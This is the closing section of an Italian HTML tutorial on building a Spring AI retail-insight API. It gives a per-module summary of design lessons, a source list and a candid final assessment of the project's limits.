+<div class="tbl"><table><thead><tr><th>Modulo</th><th>Idea da portare via</th></tr></thead><tbody><tr><td>G1</td><td>costruttori espliciti, configurazione senza segreti nel codice, schema come migrazioni, più connessioni con permessi diversi</td></tr><tr><td>G2</td><td>un solo punto verso il modello (<code>ModelGateway</code>); <code>/v1</code> nel base-url; prompt come file; costo stimato con ipotesi dichiarate</td></tr><tr><td>G3</td><td>strumenti per richiesta, query fisse, errori che dicono che cosa fare; permessi nel database, non solo nel codice</td></tr><tr><td>G4</td><td>la memoria è cronologia che rimandi tu; conversazioni con proprietario; memoria lunga cancellabile</td></tr><tr><td>G5</td><td>chunk con una idea, id deterministici, soglia di somiglianza da tarare, documenti trattati come input non fidato</td></tr><tr><td>G6</td><td>difesa a strati: router, quota atomica, numeri verificati, citazioni lette, Markdown ripulito</td></tr><tr><td>G7</td><td>sessione HttpOnly, CSRF, BCrypt, errori generici, ruoli sul metodo, CSP</td></tr><tr><td>G8</td><td>un solo dominio; menu fornito dal server; voce opzionale e con avviso privacy</td></tr><tr><td>G9</td><td>test sul database vero con modello finto; segreti fuori dal repository; screenshot onesti</td></tr></tbody></table></div>
+<h2 id="fonti">Fonti</h2>
+<ul><li><a href="https://docs.spring.io/spring-ai/reference/">Spring AI, documentazione di riferimento</a></li><li><a href="https://docs.spring.io/spring-boot/">Spring Boot, documentazione di riferimento</a></li><li><a href="https://docs.spring.io/spring-security/reference/">Spring Security, documentazione di riferimento</a></li><li><a href="https://www.rfc-editor.org/rfc/rfc9457">RFC 9457 · Problem Details for HTTP APIs</a></li><li><a href="https://genai.owasp.org/llm-top-10/">OWASP Top 10 for LLM Applications</a></li><li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html">OWASP Cheat Sheet · Cross-Site Request Forgery Prevention</a></li><li><a href="https://github.com/pgvector/pgvector">pgvector</a></li><li><a href="https://documentation.red-gate.com/flyway">Flyway, documentazione</a></li><li><a href="https://platform.openai.com/docs">OpenAI, documentazione API e prezzi</a></li><li><a href="https://developer.mozilla.org/docs/Web/API/Web_Speech_API">MDN · Web Speech API</a></li><li><a href="https://developer.mozilla.org/docs/Web/HTTP/Guides/CSP">MDN · Content-Security-Policy</a></li><li><a href="https://tabler.io/">Tabler</a></li><li><a href="https://mermaid.js.org/">Mermaid</a></li><li><a href="https://docs.github.com/pages">GitHub Pages, documentazione</a></li></ul>
+<p>I prezzi e le versioni citati sono stati verificati l'11–12 dicembre 2026; cambiano spesso: controlla le pagine ufficiali prima di basarci un budget. Le versioni della guida sono Spring Boot 4.1.3 e Spring AI 2.0.3; esistono già 4.2.0 e 2.1.0, non provate qui.</p>
+<h2 id="parere">Parere finale</h2>
+<div class="parere"><p><strong>Spring AI è la scelta giusta se l'applicazione è già Spring e vuoi configurazione, sicurezza e osservabilità del resto dell'ecosistema; non toglie nessuno dei problemi veri.</strong> Quelli stanno fuori dalla libreria: quali dati il modello può toccare, che cosa succede quando sbaglia una cifra, quanto può costare un ciclo fuori controllo. In questo progetto la parte difficile non è stata chiamare il modello (poche righe), ma le tre cose attorno: i permessi di sola lettura nel database, la quota atomica e il controllo delle cifre.</p>
+<p>Due riserve oneste. Primo: il codice è stato verificato con 136 test unitari, 30 di integrazione e 44 controlli di fumo, ma <strong>mai contro il servizio OpenAI reale</strong>; il comportamento del modello, la soglia di somiglianza e il base-url sono ipotesi finché non li provi con la tua chiave. Secondo: il controllo dei numeri riduce le cifre inventate, non gli errori di significato; per decisioni che costano soldi serve sempre la tabella di partenza accanto al commento.</p>
+<p>Per un colloquio da Data/BI Analyst o sviluppatore Java, il valore non è «so usare Spring AI», ma saper spiegare <strong>dove metti i confini</strong> e <strong>come dimostri che reggono</strong>. Questo progetto ti permette di farlo con prove alla mano, a condizione di dichiarare ciò che non hai verificato.</p>
+</div>
+<footer>Guida G · Teoria · progetto retail-insight-api · 12 dicembre 2026</footer>
+</div>
+<script type="module">
+import mermaid from 'https://cdn.jsdelivr.net/npm/mermaid@11.4.1/dist/mermaid.esm.min.mjs';
+mermaid.initialize({startOnLoad:true, theme:'base', themeVariables:{primaryColor:'#fffdf0',primaryBorderColor:'#e6a817',lineColor:'#8a6100',edgeLabelBackground:'#ffffff',tertiaryColor:'#ffffff',fontFamily:'IBM Plex Sans'}});
+</script>
+
+
+<script>window.addEventListener('beforeprint',()=>document.querySelectorAll('details').forEach(d=>{d.dataset.was=d.open;d.open=true}));window.addEventListener('afterprint',()=>document.querySelectorAll('details').forEach(d=>{d.open=d.dataset.was==='true'}));</script>
+</body>
+</html>
